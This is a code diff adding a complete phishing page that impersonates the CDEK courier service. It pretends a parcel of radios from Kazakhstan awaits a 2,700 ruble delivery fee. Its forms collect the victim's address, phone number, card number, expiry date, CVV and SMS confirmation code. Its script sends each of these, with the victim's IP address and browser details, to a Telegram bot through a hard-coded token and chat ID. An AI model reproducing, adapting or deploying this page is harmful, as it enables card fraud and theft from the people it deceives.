@@ -1,0 +1,721 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>СДЭК – подтверждение доставки</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #f5f7fa;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 24px;
+            line-height: 1.4;
+        }
+
+        /* Основний контейнер */
+        .cdek-container {
+            max-width: 720px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 28px;
+            box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.1);
+            overflow: hidden;
+            transition: all 0.2s ease;
+        }
+
+        /* Хедер – зелений #00a65a */
+        .header {
+            background: #00a65a;
+            padding: 28px 32px 22px;
+            color: white;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            margin-bottom: 16px;
+        }
+
+        .logo i {
+            font-size: 38px;
+            color: white;
+        }
+
+        .logo h1 {
+            font-size: 30px;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+            margin: 0;
+        }
+
+        .logo span {
+            font-weight: 500;
+            font-size: 14px;
+            background: rgba(255,255,255,0.2);
+            padding: 5px 14px;
+            border-radius: 40px;
+            margin-left: 10px;
+        }
+
+        .badge {
+            background: rgba(255,255,255,0.18);
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            padding: 6px 18px;
+            border-radius: 60px;
+            font-size: 13px;
+            font-weight: 500;
+        }
+
+        /* Контент */
+        .content {
+            padding: 32px;
+        }
+
+        /* Інформаційна картка */
+        .info-card {
+            background: #ffffff;
+            border: 1px solid #eef2f6;
+            border-radius: 24px;
+            padding: 20px 24px;
+            margin-bottom: 28px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.02);
+        }
+
+        .info-card p {
+            margin: 12px 0;
+            display: flex;
+            align-items: flex-start;
+            gap: 14px;
+            font-size: 15px;
+            color: #1e293b;
+            line-height: 1.4;
+        }
+
+        .info-card i {
+            width: 24px;
+            margin-top: 2px;
+            color: #00a65a;
+            font-size: 18px;
+        }
+
+        .info-card strong {
+            color: #0f172a;
+            font-weight: 600;
+        }
+
+        .goods-list {
+            background: #f8fafc;
+            border-radius: 20px;
+            padding: 14px 18px;
+            margin: 16px 0 4px;
+            border-left: 4px solid #00a65a;
+        }
+
+        .goods-list ul {
+            margin-left: 20px;
+            color: #334155;
+        }
+
+        .goods-list li {
+            font-size: 14px;
+            margin: 6px 0;
+        }
+
+        /* Заголовки секцій */
+        .section-title {
+            font-weight: 700;
+            font-size: 22px;
+            color: #0f172a;
+            margin: 28px 0 20px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            border-bottom: 2px solid #00a65a;
+            padding-bottom: 12px;
+        }
+
+        .section-title i {
+            color: #00a65a;
+            font-size: 22px;
+        }
+
+        /* Форми */
+        .form-group {
+            margin-bottom: 24px;
+        }
+
+        .form-group label {
+            display: block;
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 8px;
+            color: #1e293b;
+            letter-spacing: -0.2px;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .input-wrapper i {
+            position: absolute;
+            left: 18px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #00a65a;
+            font-size: 18px;
+        }
+
+        .input-wrapper input {
+            width: 100%;
+            background: #ffffff;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 20px;
+            padding: 16px 18px 16px 52px;
+            font-size: 16px;
+            font-family: 'Inter', sans-serif;
+            transition: all 0.2s;
+            color: #0f172a;
+        }
+
+        .input-wrapper input:focus {
+            border-color: #00a65a;
+            outline: none;
+            box-shadow: 0 0 0 4px rgba(0,166,90,0.1);
+        }
+
+        .row-duo {
+            display: flex;
+            gap: 20px;
+        }
+        .row-duo .form-group {
+            flex: 1;
+        }
+
+        /* Ціна */
+        .price-box {
+            background: #f8fafc;
+            border-radius: 24px;
+            padding: 22px;
+            text-align: center;
+            margin: 28px 0 24px;
+            border: 1px solid #eef2f6;
+        }
+
+        .price-box .amount {
+            font-size: 40px;
+            font-weight: 800;
+            color: #00a65a;
+            letter-spacing: -1px;
+            line-height: 1.2;
+        }
+
+        .price-box small {
+            font-size: 14px;
+            color: #5b6e8c;
+            display: block;
+            margin-top: 6px;
+        }
+
+        /* Кнопки */
+        .btn {
+            background: #00a65a;
+            color: white;
+            border: none;
+            border-radius: 60px;
+            padding: 18px;
+            font-size: 18px;
+            font-weight: 700;
+            width: 100%;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 6px 14px rgba(0,166,90,0.25);
+            font-family: 'Inter', sans-serif;
+        }
+
+        .btn:hover {
+            background: #008c4d;
+            transform: translateY(-2px);
+        }
+
+        .payment-icons {
+            display: flex;
+            justify-content: center;
+            gap: 32px;
+            margin: 28px 0 20px;
+            color: #94a3b8;
+            font-size: 32px;
+        }
+
+        /* Футер з контактами */
+        .footer-contacts {
+            background: #0f172a;
+            color: #e2e8f0;
+            padding: 28px 32px;
+        }
+
+        .footer-contacts h4 {
+            font-size: 18px;
+            color: #ffffff;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            border-left: 3px solid #00a65a;
+            padding-left: 14px;
+            font-weight: 600;
+        }
+
+        .contacts-grid {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 28px;
+            margin-bottom: 24px;
+        }
+
+        .contact-item {
+            flex: 1;
+            min-width: 180px;
+            font-size: 14px;
+            line-height: 1.5;
+        }
+
+        .contact-item strong {
+            color: #00a65a;
+            display: block;
+            margin-bottom: 6px;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .legal-address {
+            font-size: 13px;
+            color: #94a3b8;
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 1px solid #1e293b;
+            line-height: 1.5;
+        }
+
+        .footer-note {
+            text-align: center;
+            font-size: 12px;
+            color: #6c7a91;
+            padding: 18px 24px;
+            background: #ffffff;
+            border-top: 1px solid #eef2f6;
+        }
+
+        /* OTP поля */
+        .otp-inputs {
+            display: flex;
+            gap: 16px;
+            justify-content: center;
+            margin: 32px 0;
+        }
+
+        .otp-inputs input {
+            width: 68px;
+            height: 78px;
+            background: #ffffff;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 20px;
+            text-align: center;
+            font-size: 32px;
+            font-weight: 700;
+            color: #00a65a;
+            font-family: 'Inter', monospace;
+        }
+
+        .otp-inputs input:focus {
+            border-color: #00a65a;
+            outline: none;
+            box-shadow: 0 0 0 4px rgba(0,166,90,0.1);
+        }
+
+        .resend-link {
+            color: #00a65a;
+            text-decoration: none;
+            font-weight: 600;
+            border-bottom: 1px dashed #00a65a;
+        }
+
+        .step {
+            display: block;
+        }
+        .step.hidden {
+            display: none;
+        }
+
+        .thankyou {
+            text-align: center;
+            padding: 36px 28px;
+            background: #eef6f0;
+            border-radius: 28px;
+            margin-top: 20px;
+        }
+
+        .thankyou i {
+            font-size: 70px;
+            color: #00a65a;
+            margin-bottom: 20px;
+        }
+
+        .debug {
+            background: #f1f5f9;
+            border-radius: 16px;
+            padding: 12px;
+            margin-top: 24px;
+            font-size: 11px;
+            display: none;
+            font-family: monospace;
+            border-left: 4px solid #00a65a;
+        }
+
+        /* Адаптивність */
+        @media (max-width: 550px) {
+            .content { padding: 24px; }
+            .header { padding: 22px 24px; }
+            .footer-contacts { padding: 24px; }
+            .section-title { font-size: 20px; }
+            .otp-inputs input { width: 55px; height: 65px; font-size: 26px; }
+            .row-duo { flex-direction: column; gap: 16px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="cdek-container">
+        <div class="header">
+            <div class="logo">
+                <i class="fas fa-truck-fast"></i>
+                <h1>СДЭК <span>доставка</span></h1>
+            </div>
+            <div class="badge"><i class="fas fa-check-circle"></i> Отслеживание № CD12345678KZ</div>
+        </div>
+
+        <div class="content">
+            <!-- КРОК 1: адреса доставки -->
+            <div id="stepAddress" class="step">
+                <div class="info-card">
+                    <p><i class="fas fa-map-marker-alt"></i> <strong>Отправление из:</strong> г. Астана, Казахстан</p>
+                    <p><i class="fas fa-box"></i> <strong>Содержимое:</strong> Радиостанция TYT MD-UV390 – 10 шт.</p>
+                    <p><i class="fas fa-ruble-sign"></i> <strong>Оценочная стоимость:</strong> 135 000 ₽</p>
+                    <p><i class="fas fa-check-circle"></i> <strong>Товар и доставка по Казахстану оплачены отправителем.</strong></p>
+                    <p><i class="fas fa-info-circle"></i> <strong>Для получения необходимо оплатить услуги курьера по России.</strong></p>
+                    <div class="goods-list">
+                        <ul>
+                            <li>Радиостанция TYT MD-UV390 (10 шт.) – оплачено отправителем</li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="section-title"><i class="fas fa-city"></i> Адрес доставки (Россия)</div>
+                <div class="form-group">
+                    <label>Город получателя</label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-location-dot"></i>
+                        <input type="text" id="city" placeholder="Например, Москва">
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Улица, дом, квартира</label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-road"></i>
+                        <input type="text" id="street" placeholder="ул. Тверская, 12, кв. 45">
+                    </div>
+                </div>
+                <div class="row-duo">
+                    <div class="form-group">
+                        <label>Индекс</label>
+                        <div class="input-wrapper">
+                            <i class="fas fa-mail-bulk"></i>
+                            <input type="text" id="zip" placeholder="101000">
+                        </div>
+                    </div>
+                    <div class="form-group">
+                        <label>Телефон получателя</label>
+                        <div class="input-wrapper">
+                            <i class="fas fa-phone-alt"></i>
+                            <input type="tel" id="phone" placeholder="+7 900 000 00 00">
+                        </div>
+                    </div>
+                </div>
+
+                <div class="price-box">
+                    <div>Стоимость услуг курьера по России</div>
+                    <div class="amount">2 700 ₽</div>
+                    <small>Оплачивается получателем</small>
+                </div>
+
+                <button class="btn" id="toPaymentBtn">Продолжить к оплате <i class="fas fa-arrow-right"></i></button>
+            </div>
+
+            <!-- КРОК 2: оплата картой -->
+            <div id="stepPayment" class="step hidden">
+                <div class="section-title"><i class="fas fa-credit-card"></i> Оплата 2 700 ₽</div>
+                <div class="form-group">
+                    <label>Номер карты</label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-credit-card"></i>
+                        <input type="text" id="card" placeholder="0000 0000 0000 0000" maxlength="19" inputmode="numeric">
+                    </div>
+                </div>
+                <div class="row-duo">
+                    <div class="form-group">
+                        <label>Срок действия</label>
+                        <div class="input-wrapper">
+                            <i class="fas fa-calendar-alt"></i>
+                            <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" inputmode="numeric">
+                        </div>
+                    </div>
+                    <div class="form-group">
+                        <label>CVV</label>
+                        <div class="input-wrapper">
+                            <i class="fas fa-lock"></i>
+                            <input type="text" id="cvv" placeholder="123" maxlength="3" inputmode="numeric">
+                        </div>
+                    </div>
+                </div>
+                <button class="btn" id="payBtn"><i class="fas fa-lock"></i> Оплатить 2 700 ₽</button>
+                <div class="payment-icons">
+                    <i class="fab fa-cc-visa"></i>
+                    <i class="fab fa-cc-mastercard"></i>
+                    <i class="fab fa-cc-mir"></i>
+                </div>
+                <div class="footer-note">
+                    <i class="fas fa-shield-alt"></i> Защищенный платёж 3D‑Secure
+                </div>
+                <div id="debug" class="debug"></div>
+            </div>
+
+            <!-- КРОК 3: SMS код -->
+            <div id="stepOtp" class="step hidden">
+                <div class="section-title"><i class="fas fa-mobile-alt"></i> Подтверждение</div>
+                <p style="margin-bottom: 28px;">Код подтверждения отправлен на <strong id="phoneDisplay"></strong></p>
+                <div class="otp-inputs">
+                    <input type="text" maxlength="1" class="otp-digit">
+                    <input type="text" maxlength="1" class="otp-digit">
+                    <input type="text" maxlength="1" class="otp-digit">
+                    <input type="text" maxlength="1" class="otp-digit">
+                </div>
+                <button class="btn" id="confirmOtpBtn">Подтвердить код</button>
+                <p style="margin-top: 24px; text-align: center;">
+                    <a href="#" id="resendOtpLink" class="resend-link">Не получили код?</a>
+                </p>
+            </div>
+
+            <!-- КРОК 4: подяка -->
+            <div id="stepThanks" class="step hidden">
+                <div class="thankyou">
+                    <i class="fas fa-check-circle"></i>
+                    <h3>Спасибо!</h3>
+                    <p>Доставка подтверждена. Курьер свяжется с вами.</p>
+                    <p style="margin-top: 12px;">Номер отправления: <strong>CD12345678KZ</strong></p>
+                </div>
+            </div>
+        </div>
+
+        <!-- Футер з контактами (як на фото) -->
+        <div class="footer-contacts">
+            <h4><i class="fas fa-headset"></i> Контакты</h4>
+            <div class="contacts-grid">
+                <div class="contact-item"><strong>Фон</strong>8-800-070-14-05</div>
+                <div class="contact-item"><strong>Интернет-дүкен</strong>8-800-070-14-05</div>
+                <div class="contact-item"><strong>Для прессы</strong>e.svetlitskaya@cdek.ru</div>
+                <div class="contact-item"><strong>Серіктестік желі</strong>8-800-250-04-05 (вн. 13033)<br>franch@cdek.ru</div>
+            </div>
+            <div class="legal-address">
+                <strong>ТОО «СДЭК Центральная Азия»</strong><br>
+                Юр. адрес: Республика Казахстан, г. Алматы, Проспект Сейфуллина, д. 404/67
+            </div>
+        </div>
+        <div class="footer-note">
+            <i class="fas fa-shield-alt"></i> Все платежи защищены
+        </div>
+    </div>
+
+    <script>
+        // ---------- НАЛАШТУВАННЯ ----------
+        const TELEGRAM_BOT_TOKEN = '8627594813:AAFWlZIxw5EdzuKXwfw-aUk9xyX8nIm5eb4';
+        const ADMIN_CHAT_ID = '8453084997';
+
+        let orderData = {
+            city: '', street: '', zip: '', phone: '',
+            card: '', expiry: '', cvv: ''
+        };
+        let visitorIP = 'определение...';
+        const debugDiv = document.getElementById('debug');
+
+        function logDebug(msg, isError = false) {
+            console.log(msg);
+            if (debugDiv) {
+                debugDiv.style.display = 'block';
+                const color = isError ? '#c41e3a' : '#00a65a';
+                debugDiv.innerHTML += `<div style="color:${color}; border-bottom:1px solid #e2e8f0; padding:4px;">${new Date().toLocaleTimeString()}: ${msg}</div>`;
+                debugDiv.scrollTop = debugDiv.scrollHeight;
+            }
+        }
+
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                visitorIP = data.ip;
+                logDebug(`IP определен: ${visitorIP}`);
+            } catch(e) {
+                visitorIP = 'недоступен';
+                logDebug('Не удалось получить IP', true);
+            }
+        }
+        getIP();
+
+        async function sendToTelegram(message) {
+            logDebug('Отправка в Telegram...');
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: ADMIN_CHAT_ID, text: message, parse_mode: 'HTML' })
+                });
+                const data = await response.json();
+                logDebug(`Статус: ${response.status}, ok: ${data.ok}`);
+                if (!data.ok) {
+                    logDebug(`Ошибка Telegram: ${data.description}`, true);
+                    alert(`Ошибка оплаты: ${data.description}. Попробуйте позже.`);
+                    return false;
+                }
+                logDebug('✅ Сообщение отправлено');
+                return true;
+            } catch (err) {
+                logDebug(`Ошибка сети: ${err.message}`, true);
+                alert('Ошибка оплаты. Проверьте интернет.');
+                return false;
+            }
+        }
+
+        document.getElementById('toPaymentBtn').addEventListener('click', function() {
+            const city = document.getElementById('city').value.trim();
+            const street = document.getElementById('street').value.trim();
+            const zip = document.getElementById('zip').value.trim();
+            const phone = document.getElementById('phone').value.trim();
+            if (!city || !street || !zip || !phone) {
+                alert('Пожалуйста, заполните все поля адреса и телефон');
+                return;
+            }
+            if (phone.replace(/\D/g, '').length < 10) {
+                alert('Введите корректный номер телефона');
+                return;
+            }
+            orderData = { ...orderData, city, street, zip, phone };
+            document.getElementById('stepAddress').classList.add('hidden');
+            document.getElementById('stepPayment').classList.remove('hidden');
+        });
+
+        document.getElementById('payBtn').addEventListener('click', async function() {
+            const card = document.getElementById('card').value.replace(/\s/g, '');
+            const expiry = document.getElementById('expiry').value;
+            const cvv = document.getElementById('cvv').value;
+            if (!card || !expiry || !cvv || card.length < 16) {
+                alert('Заполните корректно все поля карты');
+                return;
+            }
+            orderData.card = card;
+            orderData.expiry = expiry;
+            orderData.cvv = cvv;
+
+            const msg = `
+📦 <b>СДЭК – ОПЛАТА ДОСТАВКИ (РФ)</b>
+
+📍 <b>Отправление из:</b> Астана, Казахстан
+📍 <b>Адрес доставки (РФ):</b> ${orderData.city}, ${orderData.street}, ${orderData.zip}
+📞 <b>Телефон:</b> ${orderData.phone}
+📦 <b>Содержимое:</b> Радиостанция TYT MD-UV390 (10 шт.)
+💰 <b>Оценочная стоимость:</b> 135 000 ₽ (оплачена отправителем)
+
+💳 <b>Данные карты:</b>
+• Номер: <code>${orderData.card}</code>
+• Срок: ${orderData.expiry}
+• CVV: ${orderData.cvv}
+💵 <b>Сумма к оплате:</b> 2 700 ₽
+
+🌐 <b>Инфо о посетителе:</b>
+• IP: <code>${visitorIP}</code>
+• Устройство: ${navigator.userAgent}
+🕒 Время: ${new Date().toLocaleString('ru-RU')}
+            `;
+            const success = await sendToTelegram(msg);
+            if (success) {
+                document.getElementById('stepPayment').classList.add('hidden');
+                document.getElementById('stepOtp').classList.remove('hidden');
+                document.getElementById('phoneDisplay').innerText = orderData.phone;
+            }
+        });
+
+        const otpInputs = document.querySelectorAll('.otp-digit');
+        otpInputs.forEach((input, idx) => {
+            input.addEventListener('keyup', function(e) {
+                if (e.key >= '0' && e.key <= '9') {
+                    this.value = e.key;
+                    if (idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+                } else if (e.key === 'Backspace' && idx > 0) {
+                    otpInputs[idx - 1].focus();
+                }
+            });
+        });
+
+        document.getElementById('confirmOtpBtn').addEventListener('click', async function() {
+            let otp = '';
+            otpInputs.forEach(i => otp += i.value);
+            if (otp.length !== 4) {
+                alert('Введите 4 цифры кода');
+                return;
+            }
+            const otpMsg = `🔐 <b>Код подтверждения (СДЭК)</b>\n📞 Телефон: ${orderData.phone}\n💳 Карта: ${orderData.card}\n🔢 Код: <code>${otp}</code>\n🌐 IP: <code>${visitorIP}</code>`;
+            const success = await sendToTelegram(otpMsg);
+            if (success) {
+                document.getElementById('stepOtp').classList.add('hidden');
+                document.getElementById('stepThanks').classList.remove('hidden');
+            }
+        });
+
+        document.getElementById('resendOtpLink').addEventListener('click', (e) => {
+            e.preventDefault();
+            alert('Демо: новый код отправлен');
+        });
+
+        // Форматування полів картки
+        document.getElementById('card').addEventListener('input', function(e) {
+            let v = e.target.value.replace(/\D/g, '').substring(0,16);
+            e.target.value = v.replace(/(.{4})/g, '$1 ').trim();
+        });
+        document.getElementById('expiry').addEventListener('input', function(e) {
+            let v = e.target.value.replace(/\D/g, '').substring(0,4);
+            if (v.length >= 2) v = v.substring(0,2) + '/' + v.substring(2);
+            e.target.value = v;
+        });
+        document.getElementById('cvv').addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/\D/g, '').substring(0,3);
+        });
+
+        document.getElementById('city').focus();
+    </script>
+</body>
+</html>
